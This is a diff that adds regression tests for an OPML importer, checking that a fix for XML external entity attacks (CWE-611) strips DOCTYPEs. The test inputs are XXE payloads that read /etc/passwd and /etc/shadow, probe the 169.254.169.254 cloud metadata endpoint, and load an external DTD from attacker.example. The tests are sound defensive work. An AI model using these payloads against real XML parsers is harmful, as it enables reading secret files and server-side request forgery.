@@ -396,4 +396,92 @@ Content`;
       expect(image.attrs.height).toBe(300);
     });
   });
+
+  // Regression: CWE-611 – XXE/SSRF/LFI via resolveXmlEntities(). The helper
+  // that manually resolved SYSTEM entities was deleted; any DOCTYPE in the
+  // uploaded XML is now stripped before parsing.
+  describe("opml", () => {
+    it("should import a plain OPML outline", async () => {
+      const opml = `<?xml version="1.0"?>
+<opml version="2.0">
+  <body>
+    <outline text="First item" />
+    <outline text="Second item" url="https://example.com/feed" />
+  </body>
+</opml>`;
+      const result = await DocumentConverter.convert(
+        opml,
+        "feeds.opml",
+        "application/xml"
+      );
+      expect(result.text).toContain("First item");
+      expect(result.text).toContain("Second item");
+    });
+
+    it("should strip DOCTYPE and not expand SYSTEM entities (file://)", async () => {
+      const xxe = `<?xml version="1.0"?>
+<!DOCTYPE opml [
+  <!ENTITY xxe SYSTEM "file:///etc/passwd">
+]>
+<opml version="2.0">
+  <body>
+    <outline text="&xxe;" />
+  </body>
+</opml>`;
+      const result = await DocumentConverter.convert(
+        xxe,
+        "evil.opml",
+        "application/xml"
+      );
+      // The entity reference must not be dereferenced – result must never
+      // contain the contents of /etc/passwd.
+      expect(result.text).not.toContain("root:");
+      expect(result.text).not.toContain("/bin/");
+    });
+
+    it("should strip DOCTYPE and not expand SYSTEM entities (http://)", async () => {
+      const ssrf = `<?xml version="1.0"?>
+<!DOCTYPE opml [
+  <!ENTITY probe SYSTEM "http://169.254.169.254/latest/meta-data/">
+]>
+<opml version="2.0">
+  <body>
+    <outline text="&probe;" />
+  </body>
+</opml>`;
+      // Before the fix this triggered an outbound HTTP request during
+      // parsing. Now the DOCTYPE is stripped and the unknown entity is
+      // left unresolved (rendered literally or dropped).
+      const result = await DocumentConverter.convert(
+        ssrf,
+        "evil.opml",
+        "application/xml"
+      );
+      expect(result.text).not.toContain("ami-");
+      expect(result.text).not.toContain("instance-id");
+    });
+
+    it("should handle multi-line DOCTYPE with internal subset", async () => {
+      const opml = `<?xml version="1.0"?>
+<!DOCTYPE opml
+  PUBLIC "-//Example//DTD OPML//EN"
+  "http://attacker.example/evil.dtd"
+[
+  <!ELEMENT outline ANY>
+  <!ENTITY xxe SYSTEM "file:///etc/shadow">
+]>
+<opml version="2.0">
+  <body>
+    <outline text="safe content &xxe;" />
+  </body>
+</opml>`;
+      const result = await DocumentConverter.convert(
+        opml,
+        "evil.opml",
+        "application/xml"
+      );
+      expect(result.text).toContain("safe content");
+      expect(result.text).not.toContain("root:");
+    });
+  });
 });
